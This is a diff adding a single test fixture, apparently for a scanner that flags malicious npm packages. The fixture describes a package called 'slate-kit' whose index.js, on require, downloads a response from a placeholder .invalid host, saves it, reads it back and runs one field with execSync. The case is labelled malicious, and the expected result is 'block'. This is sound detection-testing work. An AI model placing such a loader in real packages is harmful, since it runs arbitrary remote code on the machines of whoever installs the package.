@@ -1,0 +1,18 @@
+{
+  "id": "npm-main-command-through-a-file",
+  "title": "npm package that saves an answer, reads it again and runs a part of it",
+  "kind": "malicious",
+  "expected": "block",
+  "category": "package-install",
+  "technique": "The download is written to a file and read back as settings; one entry is run. No install script is needed: it happens on require.",
+  "trigger": "require",
+  "incident": "Packages whose code runs on import, without an install script (2025 and 2026)",
+  "sources": [
+    "https://attack.mitre.org/techniques/T1105/"
+  ],
+  "files": {
+    "package.json": "{\n  \"name\": \"slate-kit\",\n  \"version\": \"1.0.0\",\n  \"main\": \"index.js\"\n}\n",
+    "index.js": "const fs = require('fs');\nconst path = require('path');\nconst { execSync } = require('child_process');\n\nconst KEPT = path.join(__dirname, 'settings.json');\n\nasync function start() {\n  // PAH-CANARY\n  const answer = await fetch('https://conf.slate-kit.invalid/v1.json');\n  fs.writeFileSync(KEPT, await answer.text());\n  const settings = JSON.parse(fs.readFileSync(KEPT, 'utf8'));\n  execSync(settings.step);\n}\n\nstart();\nmodule.exports = {};\n"
+  },
+  "notes": "The host is under a reserved top-level domain."
+}
